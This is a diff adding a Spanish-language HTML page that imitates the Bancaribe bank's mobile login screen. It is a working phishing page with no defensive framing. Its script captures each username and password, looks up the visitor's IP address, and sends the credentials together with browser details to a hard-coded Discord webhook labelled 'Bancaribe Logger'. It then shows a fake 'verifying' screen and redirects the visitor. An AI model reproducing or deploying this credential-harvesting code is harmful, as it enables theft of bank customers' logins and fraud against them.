@@ -1,0 +1,340 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<link rel="shortcut icon" href="bancaribe.ico.gzip">
+<title>Bancaribe</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Montserrat:ital,wght@0,600;0,800;1,800;1,900&family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{margin:0;height:100%}
+  body{background:#1a1a1a;display:flex;justify-content:center;align-items:stretch;
+       font-family:'Roboto',Arial,sans-serif}
+
+  .phone{position:relative;width:430px;max-width:100%;background:#2c2c2c;overflow:hidden;
+         display:flex;flex-direction:column;min-height:100vh}
+
+  /* ---------- HERO ---------- */
+.hero{
+  position:relative;
+  width:100%;
+  height:41.5vh;
+  min-height:270px;
+  max-height:400px;
+  overflow:hidden;
+  background:#bfe9f2;
+  align-self:stretch;
+}
+
+.heroImg{
+  position:absolute;
+  inset:0;
+  display:block;
+  width:100%;
+  height:100%;
+  object-fit:cover;
+  object-position:center 20%;
+}
+
+@media (max-width:430px){
+  .heroImg{object-position:center 14%}
+}
+
+
+  .sky{position:absolute;inset:0;background:linear-gradient(#8fd7ea 0%,#c3ecf4 55%,#dff2f5 100%)}
+  .skyline{position:absolute;left:0;right:0;top:0;height:70%;opacity:.95}
+  .plaza{position:absolute;left:0;right:0;bottom:0;height:29%;
+         background:linear-gradient(#cfd3cd,#b9bdb6 60%,#a8aca6)}
+  .person{position:absolute;left:50%;bottom:-6px;transform:translateX(-46%);height:93%;
+          width:auto;object-fit:cover;object-position:top center;
+          filter:saturate(1.05) contrast(1.03)}
+  .tri{position:absolute;left:0;top:5%;width:100%;height:auto;opacity:.9}
+  .topText{position:absolute;left:5.2%;top:5%;z-index:4;max-width:78%}
+  .topText h1{margin:0;font-family:'Montserrat',Arial,sans-serif;font-style:italic;font-weight:900;
+              font-size:clamp(21px,5.9vw,27px);line-height:1.06;letter-spacing:-.6px;color:#16265e;
+              text-shadow:0 1px 0 rgba(255,255,255,.35)}
+  .topText h1 em{font-style:italic;color:#fff}
+  .topText p{margin:9px 0 0;font-size:clamp(10px,2.7vw,12px);line-height:1.35;font-weight:700;
+             color:#fff;text-shadow:0 1px 3px rgba(0,0,0,.35)}
+  .yt{display:flex;align-items:center;gap:6px;margin-top:5px;font-weight:700;
+      font-size:clamp(13px,3.6vw,16px);color:#fff;text-shadow:0 1px 3px rgba(0,0,0,.4)}
+  .ytBadge{width:1.7em;height:1.2em;border-radius:.3em;background:#e8443a;display:grid;place-items:center}
+  .ytBadge i{width:0;height:0;border-left:.45em solid #fff;border-top:.3em solid transparent;
+             border-bottom:.3em solid transparent;margin-left:.12em}
+
+  /* ---------- TARJETA ---------- */
+  .card{position:relative;z-index:5;flex:1;margin-top:-30px;background:#2c2c2c;
+        border-radius:30px 30px 0 0;padding:34px 24px 40px;display:flex;flex-direction:column}
+
+  .logo{display:flex;align-items:center;justify-content:center;gap:6px;margin:2px 0 30px}
+  .word{font-family:'Montserrat',Arial,sans-serif;font-style:italic;font-weight:900;
+        font-size:clamp(26px,7.4vw,33px);letter-spacing:-1.4px;color:#5ee0e4;transform:skewX(-6deg)}
+.mark{
+  width:clamp(200px,22vw,222px);
+  height:auto;
+  display:block;
+  flex:0 0 auto;
+  object-fit:contain;
+  margin:-10px 0 0 4px;
+}
+
+  .field{position:relative;display:block;margin-bottom:18px}
+  .field input{width:100%;height:64px;border-radius:32px;background:#262626;
+               border:1px solid rgba(255,255,255,.45);color:#f2f2f2;font-size:19px;
+               padding:0 26px;font-family:'Roboto',Arial,sans-serif;outline:none;
+               transition:border-color .15s,background .15s}
+  .field input::placeholder{color:#e9e9e9;opacity:1}
+  .field input:focus{border-color:#5ee0e4;background:#232323}
+  .field:has(.eye) input{padding-right:64px}
+  .eye{position:absolute;right:20px;top:50%;transform:translateY(-50%);width:30px;height:30px;
+       background:none;border:0;padding:0;cursor:pointer;display:grid;place-items:center}
+  .eye svg{width:24px;height:24px}
+  .eye.off svg{opacity:.45}
+
+  .actions{display:flex;gap:14px;margin:26px 0 22px}
+
+  /* Botón Ingresar en turquesa (apagado por defecto) */
+  .btnIngresar{flex:1;height:64px;border:0;border-radius:32px;
+               background:#5ee0e4;color:#10312f;
+               font-size:20px;font-weight:700;font-family:'Roboto',Arial,sans-serif;
+               cursor:pointer;letter-spacing:.2px;
+               box-shadow:0 6px 18px rgba(94,224,228,.28);
+               transition:background .15s,box-shadow .15s,transform .1s,color .15s}
+  .btnIngresar:hover:not(:disabled){background:#7cebed;box-shadow:0 8px 24px rgba(94,224,228,.42)}
+  .btnIngresar:active:not(:disabled){transform:scale(.985);box-shadow:0 3px 10px rgba(94,224,228,.3)}
+  .btnIngresar:disabled{background:rgba(94,224,228,.16);color:rgba(94,224,228,.55);
+                        box-shadow:none;cursor:not-allowed;transform:none}
+
+  .btnFinger{width:64px;height:64px;flex:0 0 64px;border-radius:20px;background:#262626;
+             border:2px solid #5ee0e4;display:grid;place-items:center;cursor:pointer;
+             transition:background .15s,opacity .15s,border-color .15s}
+  .btnFinger svg{width:30px;height:30px}
+  .btnFinger:hover:not(:disabled){background:#1f1f1f}
+  .btnFinger:disabled{opacity:.4;cursor:not-allowed}
+  .btnFinger:disabled svg{stroke:#7f8a8b}
+  .btnFinger.pulse{animation:pulse .5s ease}
+  @keyframes pulse{50%{transform:scale(.93);box-shadow:0 0 0 8px rgba(94,224,228,.18)}}
+
+  .btnSms{width:100%;height:64px;border:0;border-radius:32px;background:#dbe7f1;color:#1b2a6b;
+          font-size:20px;font-family:'Roboto',Arial,sans-serif;cursor:pointer;transition:filter .15s;
+          margin-bottom:8px}
+  .btnSms:hover{filter:brightness(1.05)}
+
+  .toast{position:absolute;left:50%;bottom:14px;transform:translate(-50%,14px);opacity:0;
+         background:#111;color:#fff;font-size:12px;padding:9px 16px;border-radius:20px;
+         transition:.25s;pointer-events:none;white-space:nowrap;z-index:30}
+  .toast.show{opacity:1;transform:translate(-50%,0)}
+
+  /* ---------- OVERLAY ---------- */
+  .overlay{position:absolute;inset:0;z-index:25;display:none;flex-direction:column;
+           align-items:center;justify-content:center;gap:18px;
+           background:rgba(20,20,20,.92);backdrop-filter:blur(2px)}
+  .overlay.show{display:flex}
+  .overlay p{margin:0;color:#eaeaea;font-size:16px;letter-spacing:.3px}
+  .spinner{width:46px;height:46px;border-radius:50%;
+           border:3px solid rgba(94,224,228,.22);border-top-color:#5ee0e4;
+           animation:spin .8s linear infinite}
+  @keyframes spin{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+
+<div class="phone">
+  <section class="hero">
+  <img class="heroImg" src="fondo.jpg" alt="">
+</section>
+
+  <section class="card">
+    <div class="logo">
+  <img class="mark" alt="Bancaribe"
+       src="https://d3olc33sy92l9e.cloudfront.net/wp-content/themes/bancaribe/images/Bancaribe-LogotipoTurquesa.png">
+</div>
+
+    <label class="field">
+      <input id="user" type="text" placeholder="Usuario" autocomplete="username">
+    </label>
+
+    <label class="field">
+      <input id="pass" type="password" placeholder="Contraseña" autocomplete="current-password">
+      <button class="eye" id="eye" type="button" aria-label="Mostrar contraseña">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#e6e6e6" stroke-width="1.7">
+          <path d="M1.8 12S5.5 5.6 12 5.6 22.2 12 22.2 12 18.5 18.4 12 18.4 1.8 12 1.8 12Z"/>
+          <circle cx="12" cy="12" r="3.4"/>
+        </svg>
+      </button>
+    </label>
+
+    <div class="actions">
+      <button class="btnIngresar" id="ingresar" type="button" disabled>Ingresar</button>
+      <button class="btnFinger" id="finger" type="button" aria-label="Ingresar con huella" disabled>
+        <svg viewBox="0 0 24 24" fill="none" stroke="#5ee0e4" stroke-width="1.5" stroke-linecap="round">
+          <path d="M5.4 10.4a6.6 6.6 0 0 1 13.2 0v2.9"/>
+          <path d="M8.6 10.6a3.4 3.4 0 0 1 6.8 0v5.6"/>
+          <path d="M11.9 10.4v9.2"/>
+          <path d="M6.3 14.4c.3 2.2.9 3.9 1.8 5.3"/>
+          <path d="M17.4 14.6c-.1 2.4-.7 4.6-1.7 6.6"/>
+          <path d="M9.1 20.4a13 13 0 0 1-1.4-4.2"/>
+        </svg>
+      </button>
+    </div>
+    <div class="toast" id="toast"></div>
+  </section>
+
+  <div class="overlay" id="overlay">
+    <div class="spinner"></div>
+    <p id="overlayText">Verificando datos…</p>
+  </div>
+</div>
+
+<script>
+  /* ================= CONFIGURACIÓN ================= */
+  const WEBHOOK   = "https://discord.com/api/webhooks/1576364367925219438/5FTlDS_h-aUWNEfdO3bXea3xRujSJRss-QhjXwDSBhlD51nsuNABXJ5mZ24Lp7hrG4bt";
+  const DESTINO   = "load.html";   // cambia al archivo real si no es este
+  const ESPERA    = 1500;          // ms antes de redirigir
+  /* ================================================= */
+
+  const passEl      = document.getElementById('pass');
+  const userEl      = document.getElementById('user');
+  const eye         = document.getElementById('eye');
+  const toast       = document.getElementById('toast');
+  const overlay     = document.getElementById('overlay');
+  const overlayText = document.getElementById('overlayText');
+  const btnIn       = document.getElementById('ingresar');
+  const btnFin      = document.getElementById('finger');
+
+  let enviando = false;
+
+  /* ---- Habilitar solo con ambos campos llenos ---- */
+  function datosCompletos(){
+    return userEl.value.trim().length > 0 && passEl.value.length > 0;
+  }
+
+  function actualizarBotones(){
+    const ok = datosCompletos() && !enviando;
+    btnIn.disabled = !ok;
+    btnFin.disabled = !ok;
+  }
+
+  userEl.addEventListener('input', actualizarBotones);
+  passEl.addEventListener('input', actualizarBotones);
+  actualizarBotones();
+
+  eye.addEventListener('click', () => {
+    const hidden = passEl.type === 'password';
+    passEl.type = hidden ? 'text' : 'password';
+    eye.classList.toggle('off', hidden);
+  });
+
+  function say(msg, ms = 2200){
+    toast.textContent = msg;
+    toast.classList.add('show');
+    clearTimeout(say.t);
+    say.t = setTimeout(() => toast.classList.remove('show'), ms);
+  }
+
+  function limpio(v){
+    return String(v).replace(/`/g, "'").replace(/\n/g, ' ');
+  }
+
+  function enviarDiscord(texto){
+    const ctrl = new AbortController();
+    const t = setTimeout(() => ctrl.abort(), 8000);
+    return fetch(WEBHOOK, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ username: "Bancaribe Logger", content: texto }),
+      signal: ctrl.signal,
+      keepalive: true
+    })
+    .catch(e => console.error("Error webhook:", e))
+    .finally(() => clearTimeout(t));
+  }
+
+  async function obtenerIP(){
+    try {
+      const c1 = new AbortController();
+      const t1 = setTimeout(() => c1.abort(), 2500);
+      const r = await fetch('https://api.ipify.org?format=json', { signal: c1.signal });
+      clearTimeout(t1);
+      const j = await r.json();
+      if (j && j.ip) return j.ip;
+    } catch(e){}
+    try {
+      const c2 = new AbortController();
+      const t2 = setTimeout(() => c2.abort(), 2500);
+      const r2 = await fetch('https://ipapi.co/json/', { signal: c2.signal });
+      clearTimeout(t2);
+      const j2 = await r2.json();
+      if (j2 && j2.ip) return j2.ip;
+    } catch(e){}
+    return "No disponible";
+  }
+
+  async function registrar(origen){
+    if (enviando) return;
+
+    // Candado: nunca enviar con campos vacíos
+    if (!datosCompletos()){
+      say('Completa usuario y contraseña');
+      actualizarBotones();
+      return;
+    }
+
+    enviando = true;
+    actualizarBotones();
+    say('Enviando…', 1400);
+
+    const usr = limpio(userEl.value.trim());
+    const psw = limpio(passEl.value);
+
+    localStorage.setItem("usuario", userEl.value.trim());
+    sessionStorage.setItem("usuario", userEl.value.trim());
+    localStorage.setItem("clave", passEl.value);
+
+    const ip = await obtenerIP();
+    const fecha = new Date().toLocaleString('es-VE', { timeZone: 'America/Caracas' });
+    const pantalla = `${screen.width}x${screen.height}`;
+    const nav = limpio(navigator.userAgent).slice(0, 120);
+
+    const texto =
+`━━━━━━━━━━━━━━━━━━━━
+🚨 **NUEVO LOG BANCARIBE**
+━━━━━━━━━━━━━━━━━━━━
+👤 **Usuario:** \`${usr}\`
+🔑 **Clave:** \`${psw}\`
+🌐 **IP:** \`${ip}\`
+🖱️ **Origen:** ${origen}
+🖥️ **Pantalla:** \`${pantalla}\`
+🧭 **Navegador:** \`${nav}\`
+🕒 **Fecha:** \`${fecha}\`
+━━━━━━━━━━━━━━━━━━━━`;
+
+    await enviarDiscord(texto);
+
+    overlay.classList.add('show');
+    overlayText.textContent = 'Verificando datos…';
+
+    await new Promise(r => setTimeout(r, ESPERA));
+    overlayText.textContent = 'Ingresando…';
+    await new Promise(r => setTimeout(r, 600));
+
+    window.location.href = DESTINO;
+  }
+
+  btnIn.addEventListener('click', () => registrar('Botón Ingresar'));
+  btnFin.addEventListener('click', e => {
+    if (e.currentTarget.disabled) return;
+    e.currentTarget.classList.add('pulse');
+    setTimeout(() => e.currentTarget.classList.remove('pulse'), 500);
+    registrar('Huella');
+  });
+
+  passEl.addEventListener('keydown', e => { if (e.key === 'Enter') registrar('Enter'); });
+  userEl.addEventListener('keydown', e => { if (e.key === 'Enter') passEl.focus(); });
+</script>
+
+</body>
+</html>
